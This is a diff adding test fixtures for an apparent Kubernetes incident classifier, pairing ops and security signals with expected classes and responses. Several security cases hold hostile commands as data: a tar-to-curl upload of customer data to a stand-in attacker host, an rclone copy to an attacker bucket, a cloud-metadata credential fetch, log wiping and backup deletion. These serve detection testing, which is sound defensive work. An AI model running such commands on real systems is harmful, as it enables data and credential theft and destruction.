@@ -486,5 +486,246 @@
     },
     "expected_class": "reverse_shell_c2",
     "expected_action": "network_quarantine"
+  },
+  {
+    "id": "ops-storage-failed-mount",
+    "track": "ops",
+    "signal": {
+      "track": "ops",
+      "namespace": "data",
+      "workload": "postgres",
+      "pod": "postgres-0",
+      "reason": "FailedMount",
+      "details": "Multi-Attach error for volume pvc-9182 volume is already exclusively attached"
+    },
+    "expected_class": "storage_failure",
+    "expected_action": "alert_only"
+  },
+  {
+    "id": "ops-storage-enospc",
+    "track": "ops",
+    "signal": {
+      "track": "ops",
+      "namespace": "logs",
+      "workload": "loki",
+      "pod": "loki-0",
+      "reason": "CrashLoopBackOff",
+      "recent_rollout_age_sec": 7200,
+      "log_lines": ["write /var/loki/chunks/01: no space left on device ENOSPC"]
+    },
+    "expected_class": "storage_failure",
+    "expected_action": "alert_only"
+  },
+  {
+    "id": "ops-scheduling-insufficient-cpu",
+    "track": "ops",
+    "signal": {
+      "track": "ops",
+      "namespace": "ml",
+      "workload": "trainer",
+      "pod": "trainer-5f9c",
+      "reason": "Unschedulable",
+      "details": "0/3 nodes are available: 3 Insufficient cpu"
+    },
+    "expected_class": "scheduling_failure",
+    "expected_action": "alert_only"
+  },
+  {
+    "id": "ops-scheduling-taint-mismatch",
+    "track": "ops",
+    "signal": {
+      "track": "ops",
+      "namespace": "batch",
+      "workload": "spark-exec",
+      "pod": "spark-exec-2",
+      "reason": "FailedScheduling",
+      "details": "node(s) had untolerated taint gpu=true:NoSchedule"
+    },
+    "expected_class": "scheduling_failure",
+    "expected_action": "alert_only"
+  },
+  {
+    "id": "ops-deadlock-liveness-repeated",
+    "track": "ops",
+    "signal": {
+      "track": "ops",
+      "namespace": "payments",
+      "workload": "settlement",
+      "pod": "settlement-6b2",
+      "reason": "Unhealthy",
+      "restart_count": 3,
+      "recent_rollout_age_sec": 14400,
+      "details": "Liveness probe failed repeated thread deadlock"
+    },
+    "expected_class": "deadlock_liveness",
+    "expected_action": "restart_pod"
+  },
+  {
+    "id": "ops-deadlock-goroutine-hung",
+    "track": "ops",
+    "signal": {
+      "track": "ops",
+      "namespace": "api",
+      "workload": "gateway",
+      "pod": "gateway-9c1",
+      "reason": "Unhealthy",
+      "restart_count": 2,
+      "recent_rollout_age_sec": 7200,
+      "log_lines": ["goroutine hung event loop blocked health check timing out"]
+    },
+    "expected_class": "deadlock_liveness",
+    "expected_action": "restart_pod"
+  },
+  {
+    "id": "ops-tls-cert-expired",
+    "track": "ops",
+    "signal": {
+      "track": "ops",
+      "namespace": "ingress",
+      "workload": "api-proxy",
+      "pod": "api-proxy-4z",
+      "reason": "CrashLoopBackOff",
+      "restart_count": 4,
+      "recent_rollout_age_sec": 86400,
+      "log_lines": ["x509: certificate has expired or is not yet valid"]
+    },
+    "expected_class": "tls_cert_error",
+    "expected_action": "alert_only"
+  },
+  {
+    "id": "ops-tls-cert-manager-failure",
+    "track": "ops",
+    "signal": {
+      "track": "ops",
+      "namespace": "auth",
+      "workload": "oidc",
+      "pod": "oidc-2f",
+      "reason": "Error",
+      "restart_count": 3,
+      "recent_rollout_age_sec": 7200,
+      "log_lines": ["TLS handshake error: x509 certificate signed by unknown authority cert-manager"]
+    },
+    "expected_class": "tls_cert_error",
+    "expected_action": "alert_only"
+  },
+  {
+    "id": "sec-malware-persistence-binary-drop",
+    "track": "security",
+    "signal": {
+      "track": "security",
+      "namespace": "web",
+      "workload": "uploads",
+      "pod": "uploads-8a",
+      "rule": "Drop and execute new binary in container",
+      "priority": "Critical",
+      "raw_args": "chmod +x /tmp/implant"
+    },
+    "expected_class": "malware_persistence",
+    "expected_action": "snapshot_and_kill"
+  },
+  {
+    "id": "sec-malware-persistence-crontab",
+    "track": "security",
+    "signal": {
+      "track": "security",
+      "namespace": "app",
+      "workload": "worker",
+      "pod": "worker-3",
+      "rule": "Write below etc",
+      "priority": "Critical",
+      "raw_args": "crontab -e /etc/cron.d/backdoor authorized_keys"
+    },
+    "expected_class": "malware_persistence",
+    "expected_action": "snapshot_and_kill"
+  },
+  {
+    "id": "sec-data-exfiltration-curl-tar",
+    "track": "security",
+    "signal": {
+      "track": "security",
+      "namespace": "crm",
+      "workload": "api",
+      "pod": "api-12",
+      "rule": "Data exfiltration archive upload",
+      "priority": "Critical",
+      "raw_args": "tar -czf - /data/customers | curl --data-binary @- https://drop.evil/upload"
+    },
+    "expected_class": "data_exfiltration",
+    "expected_action": "network_quarantine"
+  },
+  {
+    "id": "sec-data-exfiltration-rclone",
+    "track": "security",
+    "signal": {
+      "track": "security",
+      "namespace": "db",
+      "workload": "pg-replica",
+      "pod": "pg-replica-0",
+      "rule": "Outbound data exfiltration",
+      "priority": "Critical",
+      "raw_args": "rclone copy /var/lib/postgresql remote:attacker-bucket"
+    },
+    "expected_class": "data_exfiltration",
+    "expected_action": "network_quarantine"
+  },
+  {
+    "id": "sec-lateral-movement-imds",
+    "track": "security",
+    "signal": {
+      "track": "security",
+      "namespace": "web",
+      "workload": "proxy",
+      "pod": "proxy-4",
+      "rule": "Contact Cloud Metadata Service From Container",
+      "priority": "Critical",
+      "raw_args": "curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/"
+    },
+    "expected_class": "lateral_movement",
+    "expected_action": "network_quarantine"
+  },
+  {
+    "id": "sec-lateral-movement-kubelet",
+    "track": "security",
+    "signal": {
+      "track": "security",
+      "namespace": "apps",
+      "workload": "renderer",
+      "pod": "renderer-1",
+      "rule": "Internal cluster pivot to kubelet",
+      "priority": "Critical",
+      "raw_args": "curl -k https://10.0.0.5:10250/pods"
+    },
+    "expected_class": "lateral_movement",
+    "expected_action": "network_quarantine"
+  },
+  {
+    "id": "sec-destructive-tampering-log-wipe",
+    "track": "security",
+    "signal": {
+      "track": "security",
+      "namespace": "auth",
+      "workload": "idp",
+      "pod": "idp-2",
+      "rule": "Clear Log Activities",
+      "priority": "Critical",
+      "raw_args": "truncate -s 0 /var/log/audit/audit.log"
+    },
+    "expected_class": "destructive_tampering",
+    "expected_action": "quarantine_workload"
+  },
+  {
+    "id": "sec-destructive-tampering-ransomware",
+    "track": "security",
+    "signal": {
+      "track": "security",
+      "namespace": "storage",
+      "workload": "fileserver",
+      "pod": "fileserver-0",
+      "rule": "Remove Bulk Data from Disk",
+      "priority": "Critical",
+      "raw_args": "ransomware mass file encrypt rm -rf /data/backups"
+    },
+    "expected_class": "destructive_tampering",
+    "expected_action": "quarantine_workload"
   }
 ]
